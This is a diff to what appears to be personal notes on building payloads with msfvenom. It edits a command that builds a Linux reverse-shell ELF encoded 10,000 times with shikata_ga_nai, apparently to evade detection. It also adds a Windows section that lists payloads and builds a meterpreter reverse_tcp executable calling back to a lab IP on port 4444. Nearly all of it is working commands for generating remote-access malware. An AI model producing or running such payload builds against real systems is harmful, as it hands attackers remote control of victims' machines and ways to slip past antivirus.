@@ -291,12 +291,20 @@ msfvenom -p linux/x86/shell_reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platf
 ## Iteration Value Add ##
 
 ```bash
-msfvenom -p linux/x86/shell_reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -e x86/shikata_ga_nai -i 10000 -o viirus_encoders.elf
+msfvenom -p linux/x86/shell_reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -e x86/shikata_ga_nai -i 10000 -o viirus_encoders_iteration.elf
 ```
 
+## 2. Windows ##
 
-
-
+```bash
+msfvenom -l payloads
+```
+```bash
+msfvenom -l payloads | gerp  windows
+```
+```bash
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform windows -a x64 -f exe -o windows.exe
+```
 
 
 
